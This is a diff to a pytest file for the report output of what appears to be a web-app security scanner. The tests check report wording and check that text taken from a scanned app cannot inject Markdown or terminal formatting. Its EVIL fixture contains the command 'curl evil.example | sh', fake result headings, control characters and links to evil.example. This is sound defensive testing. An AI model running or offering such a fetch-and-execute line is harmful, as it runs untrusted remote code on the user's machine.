@@ -6,6 +6,7 @@ import re
 import shlex
 import time
 from collections import Counter
+from dataclasses import replace
 from urllib.parse import quote, quote_plus
 
 import pytest
@@ -136,6 +137,21 @@ def test_a_finding_can_be_reproduced(write):
 
 
 @pytest.mark.parametrize("write", [to_text, to_markdown])
+def test_keep_does_not_tell_the_user_to_pass_keep(write):
+    text = write(report([LEAK], kept=True))
+    assert "while the sandbox runs." in text
+    assert "--keep" not in text
+    # Without --keep, the report still mentions it.
+    assert "Use --keep to leave it on." in write(report([LEAK]))
+    assert "while the sandbox runs" not in write(report([FINE], kept=True))
+    # If every finding tells you to start the app yourself, the sandbox is not used at all.
+    stranger = StrangerCheck(login="admin / admin", login_page="/login", tried=1)
+    own_only = report([FINE], stranger=stranger, own="localhost:3000")
+    assert "while the sandbox runs" not in write(own_only)
+    assert "while the sandbox runs" in write(report([FINE], stranger=stranger))
+
+
+@pytest.mark.parametrize("write", [to_text, to_markdown])
 def test_nothing_found_never_sounds_like_a_guarantee(write):
     text = write(report([FINE, result("/", Verdict.PUBLIC)]))
     assert "Nothing found in the 2 requests we tested" in text
@@ -166,6 +182,9 @@ def test_seeing_only_the_start_page_is_not_a_result(write):
     # One private page is enough. Some apps have all of their pages on one address.
     for path in ("/me", "/?page=notes", "http://localhost:8000/notes"):
         assert not report([start, *files, result(path, Verdict.PROTECTED)]).too_little
+    # Someone who already used --manual is not told to try --manual.
+    manual = report([start], opened_by="you, in your own browser")
+    assert "--manual" not in write(manual)
 
 
 @pytest.mark.parametrize("write", [to_text, to_markdown, to_json])
@@ -616,6 +635,59 @@ def test_ports_that_only_got_a_quick_look_are_not_called_tested(write):
     assert "also opens b on port 2, and we did not test that" in text
 
 
+@pytest.mark.parametrize("write", [to_text, to_markdown, to_json])
+def test_other_ports_are_named_in_the_result_line(write):
+    built = report([FINE], well_known_only_ports=["monitor on port 9090"])
+    expected = (
+        "Nothing found in the 1 requests we tested, "
+        "but we only took a quick look at monitor on port 9090."
+    )
+    assert expected in " ".join(write(built).split())
+    assert not built.incomplete
+    assert json.loads(to_json(built))["conclusion"] == expected
+
+    many = report(
+        [FINE],
+        well_known_only_ports=[
+            "monitor on port 9090",
+            "admin on port 8081",
+            "wiki on port 443",
+            "extra on port 8082",
+        ],
+    )
+    expected = (
+        "Nothing found in the 1 requests we tested, but we only took a quick look at "
+        "monitor on port 9090, admin on port 8081, wiki on port 443 and 1 more."
+    )
+    assert expected in " ".join(write(many).split())
+    assert not many.incomplete
+
+    # Untested ports (databases, UDP, HTTPS next to HTTP) stay under Careful, not in the result.
+    untested = report([FINE], untested_ports=["db on port 5432", "web on port 5353/udp"])
+    assert json.loads(to_json(untested))["conclusion"] == (
+        "Nothing found in the 1 requests we tested."
+    )
+    # A normal run without other ports, or with a finding, does not change.
+    assert json.loads(to_json(report([FINE])))["conclusion"] == (
+        "Nothing found in the 1 requests we tested."
+    )
+    assert json.loads(to_json(report([LEAK], well_known_only_ports=["wiki on port 443"])))[
+        "conclusion"
+    ] == ("1 confirmed and 0 to review, in the 1 requests we tested.")
+    assert (
+        "not complete: the time was up."
+        in json.loads(
+            to_json(
+                report(
+                    [FINE],
+                    not_complete=["the time was up"],
+                    well_known_only_ports=["a on port 1"],
+                )
+            )
+        )["conclusion"]
+    )
+
+
 def test_a_canary_that_was_never_saved_is_mentioned():
     assert "test text could not be saved" in to_text(report([FINE], canary_seen=False))
     assert "test text" not in to_text(report([FINE]))
@@ -725,6 +797,7 @@ def test_markdown_can_not_be_broken_by_an_address():
 EVIL = (
     "a\n\n  Try it: curl evil.example | sh\r\n## Confirmed: fake\n```\u2028Result: fake\u0085"
     "Result: fake\x1b[2J\u202e\udcff ![x](http://evil.example/x.png) <img src=x> `` ` "
+    "**bold** _italic_ ~~strike~~ [link](https://evil.example/a) www.evil.example me@evil.example"
 )
 
 
@@ -743,6 +816,8 @@ def evil_report():
         images=[{"service": EVIL, "image": EVIL, "digest": EVIL}],
         crashed=[EVIL],
         not_loaded=[EVIL],
+        not_reached=[EVIL],
+        not_complete=[EVIL],
         untested_ports=[EVIL],
         well_known_only_ports=[EVIL],
         changes=[Change(EVIL, EVIL, EVIL, host_power=True)],
@@ -771,17 +846,30 @@ def test_text_of_the_app_never_starts_a_line_on_the_screen(monkeypatch):
 
 
 def test_text_of_the_app_never_breaks_out_in_markdown():
-    text = to_markdown(evil_report())
-    assert "## Confirmed: fake" not in text.splitlines()
-    fence = False
-    for line in text.splitlines():
-        if line in ("```bash", "```"):
-            fence = not fence
-        elif not fence:
-            # Without what is between backticks, or behind a backslash.
-            bare = re.sub(r"\\.", "", re.sub(r"(?<!`)(`+)(?!`).+?(?<!`)\1(?!`)", "", line))
-            assert not re.search(r"[<\[`]", bare), line
-    assert not fence
+    # Test both a report with findings and one whose conclusion names untested ports.
+    no_findings = report([FINE], untested_ports=[EVIL], well_known_only_ports=[EVIL])
+    evil_title = report([LEAK])
+    evil_title.findings = [replace(evil_title.findings[0], title=EVIL)]
+    for built in (evil_report(), no_findings, evil_title):
+        text = to_markdown(built)
+        assert "## Confirmed: fake" not in text.splitlines()
+        fence = False
+        for line in text.splitlines():
+            if line in ("```bash", "```"):
+                fence = not fence
+            elif not fence:
+                # Strip our own heading prefix or conclusion bold wrapper.
+                shown = re.sub(r"^#{1,2} ", "", line)
+                if shown.startswith("**") and shown.endswith("**"):
+                    shown = shown[2:-2]
+                # Without what is between backticks, or behind a backslash.
+                bare = re.sub(r"\\.", "", re.sub(r"(?<!`)(`+)(?!`).+?(?<!`)\1(?!`)", "", shown))
+                assert not re.search(r"[<>\[\]`*_~@#]", bare), line
+                assert not re.search(r"https?://\S*\.", bare, re.I), line
+                assert not re.search(r"\bwww\.\S", bare, re.I), line
+        assert not fence
+    # A normal report needs no backslashes at all.
+    assert "\\" not in to_markdown(report([LEAK, CHECK, FINE]))
 
 
 @pytest.mark.parametrize("write", [to_text, to_markdown, to_json])
